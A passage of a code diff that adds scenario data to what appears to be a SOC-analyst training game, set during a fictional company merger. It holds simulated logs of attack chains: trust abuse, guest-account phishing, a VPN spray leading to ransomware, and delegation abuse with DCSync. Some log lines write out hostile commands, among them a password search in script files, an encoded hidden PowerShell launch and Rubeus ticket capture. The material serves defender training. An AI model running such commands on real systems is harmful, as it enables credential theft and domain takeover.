@@ -176,6 +176,7 @@ main#view{flex:1;overflow-y:auto;padding:4px 12px 24px;-webkit-overflow-scrollin
 html.coaching .sbody{padding-bottom:190px}html.coaching main#view{padding-bottom:170px}
 .coach-target{outline:3px solid var(--cy)!important;outline-offset:2px;animation:cpulse 1.4s infinite;border-radius:10px}
 @keyframes cpulse{50%{outline-color:rgba(63,208,224,.25)}}
+.month-h{margin:34px 2px -6px;font-family:var(--mono);font-size:13px;font-weight:700;letter-spacing:.18em;color:var(--tx);border-top:1px solid var(--bd);padding-top:16px}
 /* sheet */
 .sheet{position:absolute;inset:0;z-index:20}
 .sheet.hidden{display:none}
@@ -2440,6 +2441,1639 @@ const SCN = [
      explain:'Real attack. Covering their tracks. Disable ga.breakglass.'}
    ]}
  ]
+},
+/* =============================== MONTH 2 · WEEK 5 · MERGER =============================== */
+/* --------------------------------- NIGHT 21 --------------------------------- */
+{
+ id:'n21', num:21, week:5, name:'Day One',
+ tag:'Harborline closed the Bayline acquisition today. The forest trust went live at 18:00. Something on their side has been waiting.',
+ based:'M&A integration risk: acquired companies often bring undetected compromises with them, and a brand-new forest trust gives that compromise a bridge on Day One.',
+ brief:'Welcome to Month 2. Harborline just acquired Bayline Logistics, a Savannah trucking firm with no EDR and a lot of old habits. The trust between the two domains went live tonight. You now watch both networks.',
+ intel:[
+  'Bayline had no EDR before the acquisition. The rollout is 40% done.',
+  'Tonight: the svc_trustsync directory sync runs 23:00–02:00 (CHG-3003). Expect heavy LDAP traffic from BL-DC-01.',
+  'SID filtering on the new trust was enabled today (CHG-3001).'
+ ],
+ ents:{
+  'host:WS-BL-114':['Workstation · Bayline dispatch · primary user k.duarte · 10.50.4.114',50],
+  'host:WS-BL-201':['Workstation · Bayline finance · 10.50.4.201',50],
+  'host:BL-DC-01':['Bayline domain controller · 10.50.0.10',400],
+  'host:DC-01':['Harborline domain controller · 10.20.0.10',500],
+  'host:FS-02':['Harborline file server · finance shares · 10.20.2.15',150],
+  'user:k.duarte':['Kim Duarte · Bayline dispatcher',40],
+  'user:p.santos':['Paula Santos · Bayline finance',40],
+  'user:bl.admin':['Bayline legacy domain admin (shared, password unchanged since 2019)',120],
+  'user:svc_trustsync':['Service account · cross-forest directory sync (new today)',150],
+  'user:j.okafor':['James Okafor · Harborline IT, integration lead',40],
+  'user:adm.kowalski':['Ben Kowalski (admin) · Harborline Domain Admins',120],
+  'ip:193.233.20.44':['External · VPS · no history',0]
+ },
+ alias:{'10.50.4.114':'host:WS-BL-114','10.50.4.201':'host:WS-BL-201','10.50.0.10':'host:BL-DC-01','10.20.0.10':'host:DC-01','10.20.2.15':'host:FS-02'},
+ bg:[
+  [0.5,'ITSM',R`CHG-3001 implemented: two-way forest trust HARBORLINE ↔ BAYLINE by j.okafor. SID filtering (quarantine) enabled.`],
+  [1,'ITSM',R`CHG-3003: svc_trustsync initial directory sync 23:00–02:00. Expect high LDAP volume from BL-DC-01.`],
+  [1.5,'Intel',R`Due diligence: Bayline had no EDR. Agent rollout in progress (wave 2 tonight via SCCM). Coverage 40%.`],
+  [2,'Win 4624',R`host=WS-BL-114 type=2 account=BAYLINE\k.duarte`],
+  [130,'ITSM',R`CHG-3005: adm.kowalski validating trust from BL-DC-01 (RDP) 01:10–01:40.`],
+  [132,'Win 4624',R`host=BL-DC-01 type=10 (RDP) account=HARBORLINE\adm.kowalski src=10.20.3.50`],
+  [168,'Win 4779',R`host=BL-DC-01 account=HARBORLINE\adm.kowalski note="RDP session disconnected, not logged off"`]
+ ],
+ noise:[
+  {id:'n21a',t:26,sev:'Medium',src:'Identity',title:'Mass LDAP queries from the Bayline domain controller',
+   desc:'18,000 directory queries in ten minutes from another forest.',
+   ev:[[26,'LDAP',R`host=DC-01 account=svc_trustsync src=10.50.0.10 queries=18,000 window=10m ref=CHG-3003`,1]],
+   hint:'Ticket?',explain:'False positive. The scheduled initial sync for the new trust (CHG-3003).'},
+  {id:'n21b',t:70,sev:'High',src:'Identity',title:'Trust attributes modified on the domain controller',
+   desc:'Security attributes of a forest trust were changed.',
+   ev:[[70,'Win 4716',R`host=DC-01 trust=BAYLINE.LOCAL change="SID filtering: enabled (quarantine)" by=j.okafor ref=CHG-3001`,1]],
+   hint:'Is this change making things more or less secure?',explain:'False positive, and a good one: SID filtering blocks the classic SID-history escalation across the trust.'},
+  {id:'n21c',t:122,sev:'High',src:'EDR',title:'Executable installed with SYSTEM privileges on Bayline hosts',
+   desc:'A new agent installed as a service on dozens of Bayline machines.',
+   ev:[[122,'Sysmon 1',R`host=WS-BL-201 parent=CcmExec.exe image=EDRSetup.exe user=SYSTEM rollout=bayline-wave2 signer="EDR vendor" (valid)`,1]],
+   hint:'Parent process and the intel note.',explain:'False positive. The EDR rollout to Bayline, wave 2.'},
+  {id:'n21d',t:204,sev:'Medium',src:'File',title:'Bayline user accessed a Harborline file share',
+   desc:'Cross-forest access to a Harborline share.',
+   ev:[[203,'ITSM',R`REQ-9301 p.santos granted read access to \\FS-02\Integration for month-end mapping.`],
+       [204,'Win 5145',R`host=FS-02 account=BAYLINE\p.santos src=10.50.4.201 share=\\FS-02\Integration files=12`,1]],
+   hint:'Which share, how many files, and is there a request?',explain:'False positive. A ticketed, narrow access to the integration share. Compare it with tonight\u2019s other cross-forest file access.'}
+ ],
+ chains:[
+  {name:'Main intrusion: pre-acquisition implant → across the trust', main:true, delay:{ent:'ip:193.233.20.44',mins:40},
+   steps:[
+    {id:'n21c1',t:16,stage:'Dormant implant wakes',sev:'Medium',src:'Network',title:'Bayline workstation beaconing to a VPS since August',
+     desc:'A Bayline host with no EDR makes a tiny connection out every six hours.',
+     req:[],adds:['host:WS-BL-114','ip:193.233.20.44'],
+     ev:[[0,'Firewall',R`src=WS-BL-114 dst=193.233.20.44:443 interval=6h bytes=3KB first_seen=Aug 21 (pre-acquisition) edr=not installed`,1]],
+     hint:'Bayline had no EDR. When did this start?',
+     explain:'Real attack. An implant from before the acquisition, now one trust away from Harborline. Isolate WS-BL-114 and block the IP.'},
+    {id:'n21c2',t:50,stage:'Credential use',sev:'High',src:'Identity',title:'Shared Bayline admin used from a dispatch workstation',
+     desc:'The legacy shared domain admin authenticated from a dispatcher\u2019s PC.',
+     req:['host:WS-BL-114'],adds:['user:bl.admin'],
+     ev:[[0,'Win 4624',R`host=BL-DC-01 type=3 account=BAYLINE\bl.admin src=10.50.4.114 auth=NTLM`,1]],
+     hint:'Who should be using bl.admin from dispatch?',
+     explain:'Real attack. A shared admin with a 2019 password, used from the implanted machine. Disable bl.admin.'},
+    {id:'n21c3',t:96,stage:'Crossing the trust',sev:'High',src:'Identity',title:'Cross-forest ticket for a Harborline file server',
+     desc:'A Bayline admin requested a ticket for Harborline\u2019s finance file server.',
+     req:['user:bl.admin','host:WS-BL-114'],adds:['host:FS-02'],
+     ev:[[0,'Win 4769',R`host=DC-01 account=bl.admin@BAYLINE.LOCAL service=cifs/FS-02 client=10.50.4.114 (cross-forest referral)`,1]],
+     hint:'Compare it with p.santos\u2019s ticketed access.',
+     explain:'Real attack. The trust is working exactly as designed, for the attacker.'},
+    {id:'n21c4',t:146,stage:'Collection',sev:'High',src:'File',title:'Bayline admin read 9,400 files on the Harborline finance share',
+     desc:'Mass file access across the trust.',
+     req:['user:bl.admin'],adds:[],
+     ev:[[0,'Win 5145',R`host=FS-02 account=BAYLINE\bl.admin src=10.50.4.114 share=\\FS-02\Finance files=9,400`,1]],
+     hint:'Narrow and ticketed, or everything?',explain:'Real attack. Data theft across the new trust.'},
+    {id:'n21c5',t:196,stage:'Credential theft (Harborline admin)',sev:'Critical',src:'Sysmon',title:'LSASS read on the Bayline domain controller',
+     desc:'A Harborline domain admin left an RDP session on BL-DC-01 tonight.',
+     req:['user:bl.admin'],adds:['user:adm.kowalski'],
+     ev:[[0,'Sysmon 10',R`host=BL-DC-01 source=C:\Windows\Temp\upd.exe target=lsass.exe access=0x1FFFFF user=BAYLINE\bl.admin`,1]],
+     hint:'Which Harborline admin disconnected without logging off?',
+     explain:'Real attack. SID filtering blocked the shortcut, so the attacker stole a real Harborline admin credential instead. Disable adm.kowalski.'},
+    {id:'n21c6',t:244,stage:'Domain compromise',sev:'Critical',src:'Identity',title:'DCSync against Harborline from a Bayline workstation',fatal:true,
+     desc:'Replication of every Harborline secret requested from Bayline.',
+     req:['user:adm.kowalski'],adds:[],
+     ev:[[0,'Win 4662',R`host=DC-01 subject=HARBORLINE\adm.kowalski right=DS-Replication-Get-Changes-All src=10.50.4.114`,1]],
+     hint:'',explain:'Day One, domain gone.',
+     lose:'The acquisition came with a tenant: an implant from August. On Day One of the merger it walked across the new trust and replicated every Harborline password hash.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 22 --------------------------------- */
+{
+ id:'n22', num:22, week:5, name:'Shadow Tenant',
+ tag:'Bayline\u2019s people showed up in Harborline Teams this week as guests. One of them isn\u2019t Bayline.',
+ based:'Cross-tenant access during mergers: guest accounts from a less-secure acquired tenant inherit trust, and Teams and SharePoint misconfigurations expose sensitive data.',
+ brief:'Cross-tenant sync went live: Bayline staff now appear as guests in Harborline\u2019s Microsoft 365. Bayline never enforced MFA. What could go wrong?',
+ intel:[
+  'Guests from Bayline sign in with Bayline\u2019s policies, and Bayline has no MFA yet (SEC-412).',
+  'Harborline\u2019s "Pricing Committee" Team was accidentally set to Public last quarter.',
+  'Tonight: 37 more Bayline guests are synced (CHG-3010).'
+ ],
+ ents:{
+  'user:g.marsh':['Gina Marsh · Bayline sales (guest in Harborline tenant)',40],
+  'user:t.holm':['Tara Holm · Bayline sales (guest in Harborline tenant)',40],
+  'user:e.fontaine':['Eric Fontaine · Harborline CRM administrator',60],
+  'vendor:CrossTenantSync':['Cross-tenant sync · Bayline → Harborline · auto-redeem guest invites',150],
+  'domain:bayline-crm-sso.com':['Domain registered 6 days ago',0],
+  'domain:coastalcustoms.com':['Partner domain (Coastal Customs Brokerage)',60],
+  'ip:45.140.17.66':['External · VPS · no history',0]
+ },
+ alias:{},
+ bg:[
+  [0.5,'ITSM',R`CHG-3010: cross-tenant sync batch 2 (37 Bayline users) as guests, auto-redeem on.`],
+  [1,'Policy',R`SEC-412: guests authenticate with home-tenant policy. Bayline MFA rollout pending (target Jan 10).`],
+  [1.5,'HR',R`Bayline sales onboarding to Harborline Teams this week. Contact: t.holm.`],
+  [35,'ITSM',R`CHG-3015: e.fontaine CRM maintenance tonight 23:30–00:30 (PIM role activation expected).`]
+ ],
+ noise:[
+  {id:'n22a',t:24,sev:'Medium',src:'Identity',title:'37 guest accounts created',
+   desc:'A batch of external guest users was added to the tenant.',
+   ev:[[24,'Entra ID',R`audit action="Add user (guest)" count=37 by=CrossTenantSync source_tenant=bayline.com ref=CHG-3010`,1]],
+   hint:'Ticket?',explain:'False positive. The scheduled sync batch.'},
+  {id:'n22b',t:40,sev:'High',src:'Identity',title:'Privileged role activated at night',
+   desc:'A user activated an admin role through PIM.',
+   ev:[[40,'Entra ID',R`PIM activate role="Dynamics/CRM Administrator" user=e.fontaine justification="CHG-3015" device=compliant mfa=fido2`,1]],
+   hint:'Ticket, device, MFA?',explain:'False positive. A ticketed maintenance activation with a hardware key.'},
+  {id:'n22c',t:72,sev:'Medium',src:'Cloud',title:'Guest accessed a SharePoint site',
+   desc:'An external guest opened files on a Harborline site.',
+   ev:[[72,'SharePoint',R`view user=t.holm (guest) site=/sites/BaylineOnboarding files=6 ip=Savannah corporate egress`,1]],
+   hint:'Which site?',explain:'False positive. A Bayline salesperson on the onboarding site that was built for them.'},
+  {id:'n22d',t:150,sev:'Medium',src:'Teams',title:'External chat with an unfamiliar domain',
+   desc:'A Teams chat with a user from another organization.',
+   ev:[[150,'Teams',R`chat external_domain=coastalcustoms.com participant=broker user=r.lane topic="Customs filings Dec" (allowed partner list)`,1]],
+   hint:'Allowed partner list?',explain:'False positive. An approved partner domain.'}
+ ],
+ chains:[
+  {name:'Main intrusion: guest account → pricing data → CRM', main:true, delay:{ent:'ip:45.140.17.66',mins:30},
+   steps:[
+    {id:'n22c1',t:14,stage:'Initial access (guest, no MFA)',sev:'Low',src:'Identity',title:'Bayline guest signed in from a VPS without MFA',
+     desc:'A Bayline account authenticated from hosting infrastructure. Bayline\u2019s tenant requires no MFA.',
+     req:[],adds:['user:g.marsh','ip:45.140.17.66'],
+     ev:[[0,'Entra ID',R`signin user=g.marsh home_tenant=bayline.com result=success mfa=none ip=45.140.17.66 ua="python-requests/2.32"`,1]],
+     hint:'Salespeople don\u2019t use python-requests.',
+     explain:'Real attack. A password-only Bayline account, now a guest inside Harborline. Disable g.marsh and block the IP.'},
+    {id:'n22c2',t:48,stage:'Discovery',sev:'Medium',src:'Cloud',title:'Guest enumerated the whole directory and every Team',
+     desc:'One guest listed 3,800 users and 140 Teams in two minutes.',
+     req:['user:g.marsh'],adds:[],
+     ev:[[0,'Graph',R`user=g.marsh (guest) api=/users?$top=999 & /groups?$filter=resourceProvisioningOptions/Any(x:x eq 'Team') results=3,812 users, 140 teams ip=45.140.17.66`,1]],
+     hint:'Compare it with t.holm\u2019s activity.',explain:'Real attack. Reconnaissance from a guest account.'},
+    {id:'n22c3',t:96,stage:'Access abuse',sev:'High',src:'Teams',title:'Guest joined a sensitive Team that was left public',
+     desc:'A guest joined "Pricing Committee" through self-service.',
+     req:['user:g.marsh'],adds:[],
+     ev:[[0,'Teams',R`audit user=g.marsh action=join team="Harborline Pricing Committee" method=public-team (misconfigured) ip=45.140.17.66`,1]],
+     hint:'Read the intel note.',explain:'Real attack. A misconfiguration turned into an open door.'},
+    {id:'n22c4',t:146,stage:'Collection',sev:'High',src:'Cloud',title:'Guest downloaded 860 pricing files',
+     desc:'Bulk download from the Pricing Committee site.',
+     req:['user:g.marsh'],adds:[],
+     ev:[[0,'SharePoint',R`download user=g.marsh (guest) site=/sites/PricingCommittee files=860 ip=45.140.17.66`,1]],
+     hint:'Bulk and scripted?',explain:'Real attack. Every contract rate Harborline has.'},
+    {id:'n22c5',t:196,stage:'Internal phishing',sev:'High',src:'Teams',title:'Guest messaged the CRM admin with a "CRM access" link',
+     desc:'A Teams chat from the guest to the CRM admin, followed by an admin sign-in from the VPS.',
+     req:['user:g.marsh'],adds:['user:e.fontaine','domain:bayline-crm-sso.com'],
+     ev:[[0,'Teams',R`message from=g.marsh (guest) to=e.fontaine text="Can you approve my CRM access? https://bayline-crm-sso.com/approve"`,1],
+         [6,'Entra ID',R`signin user=e.fontaine result=success mfa=satisfied ip=45.140.17.66 (via bayline-crm-sso.com proxy)`]],
+     hint:'Where did e.fontaine sign in from afterwards?',
+     explain:'Real attack. AiTM phishing through Teams, from a "trusted" guest. Disable e.fontaine and block the domain.'},
+    {id:'n22c6',t:248,stage:'Theft',sev:'Critical',src:'CRM',title:'Full CRM export by the admin account from a VPS',fatal:true,
+     desc:'All accounts, contacts and opportunities exported.',
+     req:['user:e.fontaine'],adds:[],
+     ev:[[0,'CRM',R`export object=ALL rows=1.4M user=e.fontaine ip=45.140.17.66`,1]],
+     hint:'',explain:'The guest walked out with the customer base.',
+     lose:'A Bayline password with no MFA became a guest in Harborline, joined a Team left public, phished the CRM admin and exported 1.4 million customer records.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 23 --------------------------------- */
+{
+ id:'n23', num:23, week:5, name:'Legacy VPN',
+ tag:'Bayline\u2019s old SSL VPN has no MFA and three weeks left to live. Someone found it first.',
+ based:'Legacy remote-access appliances without MFA inherited in acquisitions, a leading ransomware entry point through password spraying against SSL VPNs.',
+ brief:'Bayline\u2019s ancient SSL VPN is scheduled for retirement on Dec 15. Until then it\u2019s still on the internet, still password-only, and still fronting their dispatch servers.',
+ intel:[
+  'BL-VPN-01 retires Dec 15 (CHG-3020). Password-only until then.',
+  'Audit finding BL-AUD-3: Bayline\u2019s backup service account svc_veeam_bl is a Domain Admin.',
+  'Tonight: Harborline\u2019s backup team changes Bayline retention (CHG-3024), and m.ives (Bayline IT) patches the dispatch server (REQ-9320).'
+ ],
+ ents:{
+  'host:BL-VPN-01':['Bayline legacy SSL VPN · password-only · retiring Dec 15 · 10.50.0.2',200],
+  'host:BL-DISPATCH-01':['Bayline dispatch server · truck routing · 10.50.2.10',300],
+  'host:BL-BKP-01':['Bayline backup server · 10.50.1.30',150],
+  'user:r.stroud':['Rob Stroud · Bayline dispatcher',40],
+  'user:n.kemp':['Nell Kemp · Bayline driver manager',40],
+  'user:m.ives':['Mara Ives · Bayline IT',40],
+  'user:u.brandt':['Uwe Brandt · Bayline regional manager',40],
+  'user:svc_veeam_bl':['Bayline backup service account · member of Domain Admins (BL-AUD-3)',150],
+  'ip:94.232.41.105':['External · VPS · no history',0],
+  'ip:194.165.16.12':['External · VPS · brute-force source',0]
+ },
+ alias:{'10.50.0.2':'host:BL-VPN-01','10.50.2.10':'host:BL-DISPATCH-01','10.50.1.30':'host:BL-BKP-01'},
+ bg:[
+  [0.5,'ITSM',R`CHG-3020: retire BL-VPN-01 after Bayline users migrate to Harborline VPN (Dec 15).`],
+  [1,'Audit',R`BL-AUD-3: svc_veeam_bl is a member of Domain Admins (remediation: Q1).`],
+  [1.5,'ITSM',R`REQ-9320: m.ives patching BL-DISPATCH-01 tonight 00:30–01:30 via Harborline VPN.`],
+  [2,'HR',R`u.brandt on vacation in Munich until Dec 12 (approved remote access).`],
+  [3,'ITSM',R`CHG-3024: Harborline backup team aligns Bayline retention to 30 days tonight.`]
+ ],
+ noise:[
+  {id:'n23a',t:22,sev:'Medium',src:'VPN',title:'VPN login from a new country',
+   desc:'A Bayline user connected from Germany.',
+   ev:[[22,'VPN',R`connect user=u.brandt gateway=Harborline-VPN src=Munich,DE device=compliant mfa=yes`,1]],
+   hint:'Check HR.',explain:'False positive. On approved vacation, via Harborline\u2019s VPN with MFA.'},
+  {id:'n23b',t:64,sev:'Medium',src:'VPN',title:'Repeated failed VPN logins for one user',
+   desc:'Six failures, then a lockout.',
+   ev:[[64,'VPN',R`gateway=BL-VPN-01 user=n.kemp failures=6 src=her home ISP (usual) note="password changed 20:15"`,1]],
+   hint:'Usual source? Recent password change?',explain:'False positive. A stale password after a change, from her usual home IP.'},
+  {id:'n23c',t:118,sev:'High',src:'Identity',title:'RDP to the dispatch server at night',
+   desc:'An interactive logon to the Bayline dispatch server.',
+   ev:[[118,'Win 4624',R`host=BL-DISPATCH-01 type=10 account=BAYLINE\m.ives src=Harborline-VPN (MFA) ref=REQ-9320`,1]],
+   hint:'Which VPN, and is there a ticket?',explain:'False positive. Ticketed patching through the new, MFA-protected VPN. Compare it with the session from BL-VPN-01.'},
+  {id:'n23d',t:212,sev:'Medium',src:'Backup',title:'Backup job settings changed',
+   desc:'Retention changed on Bayline backup jobs.',
+   ev:[[212,'Veeam',R`BL-BKP-01 job=Bayline-Nightly retention 14→30 by=harborline\backupteam ref=CHG-3024`,1]],
+   hint:'More retention or less?',explain:'False positive. Retention went up, under a ticket. Compare it with backups being deleted.'}
+ ],
+ chains:[
+  {name:'Main intrusion: password spray → dispatch → ransomware', main:true, delay:{ent:'ip:94.232.41.105',mins:30},
+   steps:[
+    {id:'n23c1',t:12,stage:'Initial access (password spray)',sev:'Medium',src:'VPN',title:'Password spray against the Bayline VPN: one success',
+     desc:'2,800 failures across 410 users, then one success from a different IP.',
+     req:[],adds:['user:r.stroud','ip:94.232.41.105','host:BL-VPN-01'],
+     ev:[[-2,'VPN',R`gateway=BL-VPN-01 failures=2,800 users=410 src=194.165.16.12 window=40m`,1],
+         [0,'VPN',R`gateway=BL-VPN-01 success user=r.stroud src=94.232.41.105 mfa=none`,1]],
+     hint:'Spray from one IP, success from another.',
+     explain:'Real attack. Classic SSL VPN spraying. Disable r.stroud, block the IP, and seriously consider isolating BL-VPN-01 three weeks early.'},
+    {id:'n23c2',t:46,stage:'Lateral movement',sev:'High',src:'Identity',title:'VPN session RDP\u2019d into the dispatch server',
+     desc:'A dispatcher account opened RDP to the routing server through the legacy VPN.',
+     req:['user:r.stroud','host:BL-VPN-01'],adds:['host:BL-DISPATCH-01'],
+     ev:[[0,'Win 4624',R`host=BL-DISPATCH-01 type=10 account=BAYLINE\r.stroud src=10.50.0.2 (BL-VPN-01 pool)`,1]],
+     hint:'Compare it with m.ives\u2019s session.',explain:'Real attack. Dispatchers don\u2019t RDP to servers.'},
+    {id:'n23c3',t:92,stage:'Privilege escalation',sev:'High',src:'Sysmon',title:'Backup account password found in a script on the dispatch server',
+     desc:'A batch file on BL-DISPATCH-01 contained svc_veeam_bl\u2019s password.',
+     req:['host:BL-DISPATCH-01'],adds:['user:svc_veeam_bl'],
+     ev:[[0,'Sysmon 1',R`host=BL-DISPATCH-01 user=r.stroud cmd="findstr /si password C:\Scripts\*.bat"`,1],[1,'Win 4648',R`host=BL-DISPATCH-01 explicit_creds account=svc_veeam_bl target=BL-BKP-01`,1]],
+     hint:'Read BL-AUD-3.',explain:'Real attack. A Domain Admin password in a script. Disable svc_veeam_bl.'},
+    {id:'n23c4',t:140,stage:'Destroying recovery',sev:'Critical',src:'Backup',title:'Bayline backups deleted',
+     desc:'All restore points removed with svc_veeam_bl.',
+     req:['user:svc_veeam_bl'],adds:['host:BL-BKP-01'],
+     ev:[[0,'Veeam',R`BL-BKP-01 delete restore_points=ALL by=svc_veeam_bl src=10.50.2.10`,1]],
+     hint:'Compare it with the retention change.',explain:'Real attack. Last warning before encryption.'},
+    {id:'n23c5',t:186,stage:'Staging',sev:'Critical',src:'EDR',title:'Encryptor copied to 22 Bayline servers',
+     desc:'The same binary dropped on every Bayline server with the backup account.',
+     req:['user:svc_veeam_bl'],adds:[],
+     ev:[[0,'EDR',R`file_create name=svch0st.exe hosts=22 via=SMB as svc_veeam_bl (EDR coverage partial)`,1]],
+     hint:'Last chance.',explain:'Real attack. Detonation is next.'},
+    {id:'n23c6',t:232,stage:'Impact (ransomware)',sev:'Critical',src:'EDR',title:'Ransomware across Bayline: dispatch is down',fatal:true,
+     desc:'Encryption on every Bayline server.',
+     req:['user:svc_veeam_bl'],adds:[],
+     ev:[[0,'EDR',R`ransomware hosts=22 incl. BL-DISPATCH-01 note=HOW_TO_RESTORE.txt`,1]],
+     hint:'',explain:'Bayline\u2019s trucks stop moving.',
+     lose:'A password-only VPN with three weeks left to live let an attacker into Bayline dispatch. By morning 400 trucks have no routes and Harborline owns the ransom note.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 24 --------------------------------- */
+{
+ id:'n24', num:24, week:5, name:'Delegation',
+ tag:'An old Bayline app server is trusted to impersonate anyone. Tonight someone makes the domain controller talk to it.',
+ based:'Kerberos unconstrained delegation combined with authentication coercion (PrinterBug/PetitPotam-style) to capture a domain controller\u2019s ticket, common in legacy environments brought in through acquisitions.',
+ brief:'Bayline\u2019s legacy invoicing app server was configured years ago with "trust this computer for delegation to any service". It\u2019s now inside Harborline\u2019s trust. A Bayline contractor supports it.',
+ intel:[
+  'BL-APP-05 has unconstrained Kerberos delegation (known risk, BL-AUD-7).',
+  'Tonight: j.okafor configures constrained delegation for the new integration service (CHG-3030), and the print spooler is disabled on DCs (CHG-3031).',
+  'Contractors: c.lindqvist (app support) and i.ivers (network) both have night tickets.'
+ ],
+ ents:{
+  'host:BL-APP-05':['Bayline legacy invoicing server · unconstrained delegation (BL-AUD-7) · 10.50.2.25',150],
+  'host:WS-BL-230':['Contractor laptop · c.lindqvist · 10.50.4.230',50],
+  'host:DC-01':['Harborline domain controller · 10.20.0.10',500],
+  'user:c.lindqvist':['Carl Lindqvist · Bayline contractor (app support)',40],
+  'user:i.ivers':['Ines Ivers · network contractor',40],
+  'user:j.okafor':['James Okafor · Harborline IT, integration lead',40],
+  'key:dc01-tgt':['Captured Kerberos TGT of DC-01$ · revoking = reset DC machine password twice',0],
+  'ip:185.81.68.93':['External · VPS · no history',0]
+ },
+ alias:{'10.50.2.25':'host:BL-APP-05','10.50.4.230':'host:WS-BL-230','10.20.0.10':'host:DC-01'},
+ bg:[
+  [0.5,'Audit',R`BL-AUD-7: BL-APP-05 trusted for unconstrained delegation. Owner: Bayline app support.`],
+  [1,'ITSM',R`CHG-3030: j.okafor configures constrained delegation for svc_integration (Harborline).`],
+  [1.5,'ITSM',R`CHG-3031: disable Print Spooler on all DCs (hardening) 02:00.`],
+  [2,'ITSM',R`REQ-9340 c.lindqvist app support window 23:00–01:00. REQ-9342 i.ivers switch config 01:00–02:00.`],
+  [5,'Proxy',R`host=WS-BL-230 user=c.lindqvist GET https://free-invoice-tools.net/patcher.zip`]
+ ],
+ noise:[
+  {id:'n24a',t:28,sev:'High',src:'Identity',title:'Kerberos delegation settings changed',
+   desc:'Delegation rights were added to an account.',
+   ev:[[28,'Win 5136',R`host=DC-01 object=svc_integration attribute=msDS-AllowedToDelegateTo value=cifs/FS-02 by=j.okafor ref=CHG-3030`,1]],
+   hint:'Constrained or unconstrained?',explain:'False positive. Constrained delegation to one service, ticketed. That\u2019s the safe kind.'},
+  {id:'n24b',t:122,sev:'Medium',src:'Identity',title:'Service stopped on a domain controller',
+   desc:'A Windows service was stopped and disabled on DC-01.',
+   ev:[[122,'Win 7040',R`host=DC-01 service=Spooler start_type=disabled by=adm.gpo ref=CHG-3031`,1]],
+   hint:'Which service, and why?',explain:'False positive. Hardening. Ironically, a few hours late for tonight.'},
+  {id:'n24c',t:70,sev:'Medium',src:'Identity',title:'Contractor logged in at night',
+   desc:'An external contractor account authenticated after hours.',
+   ev:[[70,'Win 4624',R`host=SW-CORE-02 type=3 account=i.ivers src=Harborline-VPN (MFA) ref=REQ-9342`,1]],
+   hint:'Ticket and path.',explain:'False positive. Ticketed switch work through the MFA VPN.'},
+  {id:'n24d',t:180,sev:'Low',src:'Identity',title:'Machine account password changed',
+   desc:'A computer account rotated its password.',
+   ev:[[180,'Win 4742',R`host=DC-01 object=WS-BL-201$ change=password (automatic 30-day rotation)`,1]],
+   hint:'Automatic?',explain:'False positive. Routine machine password rotation.'}
+ ],
+ chains:[
+  {name:'Main intrusion: contractor laptop → delegation abuse → DC ticket', main:true, delay:{ent:'ip:185.81.68.93',mins:30},
+   steps:[
+    {id:'n24c1',t:14,stage:'Initial access (trojanized tool)',sev:'Medium',src:'EDR',title:'Contractor ran a "patcher" from a free-tools site',
+     desc:'An unsigned tool from a download site spawned PowerShell that connected out.',
+     req:[],adds:['host:WS-BL-230','user:c.lindqvist','ip:185.81.68.93'],
+     ev:[[0,'Sysmon 1',R`host=WS-BL-230 user=c.lindqvist parent=patcher.exe image=powershell.exe cmd="-nop -w hidden -enc …"`,1],[0.3,'Sysmon 3',R`host=WS-BL-230 image=powershell.exe dst=185.81.68.93:443`,1]],
+     hint:'Where did patcher.exe come from?',explain:'Real attack. Isolate the laptop, disable the contractor account and block the IP.'},
+    {id:'n24c2',t:50,stage:'Lateral movement',sev:'High',src:'Identity',title:'Contractor account logged on to the delegation server',
+     desc:'c.lindqvist RDP\u2019d into BL-APP-05 from the infected laptop outside his support window.',
+     req:['host:WS-BL-230','user:c.lindqvist'],adds:['host:BL-APP-05'],
+     ev:[[0,'Win 4624',R`host=BL-APP-05 type=10 account=BAYLINE\c.lindqvist src=10.50.4.230`,1]],
+     hint:'Read BL-AUD-7.',explain:'Real attack. The attacker is now on a server trusted to impersonate anyone who connects to it.'},
+    {id:'n24c3',t:96,stage:'Coercion',sev:'High',src:'Identity',title:'Domain controller authenticated to the Bayline app server',
+     desc:'DC-01 was forced to connect to BL-APP-05 through the print spooler RPC interface.',
+     req:['host:BL-APP-05'],adds:['key:dc01-tgt'],
+     ev:[[0,'Win 4624',R`host=BL-APP-05 type=3 account=DC-01$ src=10.20.0.10 trigger=MS-RPRN RpcRemoteFindFirstPrinterChangeNotification`,1],[0.2,'Sysmon 1',R`host=BL-APP-05 image=Rubeus.exe args="monitor /interval:5" captured=DC-01$ TGT saved=dc01-tgt.kirbi`,1]],
+     hint:'Why would a DC log on to an app server?',explain:'Real attack. With unconstrained delegation, the DC\u2019s TGT is now cached on BL-APP-05. Revoke dc01-tgt (reset the DC machine password twice) and isolate BL-APP-05.'},
+    {id:'n24c4',t:146,stage:'Using the DC ticket',sev:'Critical',src:'Identity',title:'DC-01$ ticket used from a non-DC',
+     desc:'The domain controller\u2019s own identity requested tickets from a Bayline server.',
+     req:['key:dc01-tgt'],adds:[],
+     ev:[[0,'Win 4769',R`host=DC-01 account=DC-01$ service=ldap/DC-01 client=10.50.2.25`,1]],
+     hint:'Last chance.',explain:'Real attack. DCSync is next.'},
+    {id:'n24c5',t:196,stage:'Domain compromise',sev:'Critical',src:'Identity',title:'DCSync as the domain controller',fatal:true,
+     desc:'Replication requested with the stolen DC identity.',
+     req:['key:dc01-tgt'],adds:[],
+     ev:[[0,'Win 4662',R`host=DC-01 subject=DC-01$ right=DS-Replication-Get-Changes-All src=10.50.2.25`,1]],
+     hint:'',explain:'Every hash is gone.',
+     lose:'A contractor\u2019s "free patcher", a legacy server trusted for unconstrained delegation and one coerced login: the domain controller handed over its own identity.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 25 --------------------------------- */
+{
+ id:'n25', num:25, week:5, name:'Data Room',
+ tag:'The deal is signed, but the data room is still open, and someone just made it public.',
+ based:'Deal-room and M&A document leaks through anonymous sharing links and compromised executive assistants, often used for extortion or insider trading.',
+ brief:'Project Anchor (the Bayline deal) still has its virtual data room on Harborline SharePoint: financials, contracts, the next acquisition target. The CFO\u2019s assistant manages it.',
+ intel:[
+  'Project Anchor data room: /sites/ProjectAnchor. Access is restricted to the deal team and outside counsel.',
+  'Tonight: outside counsel (Whitlock LLP) receives a scheduled share (LGL-31).',
+  'The next acquisition target, codename "Keel", is in the data room. A leak would be market-moving.'
+ ],
+ ents:{
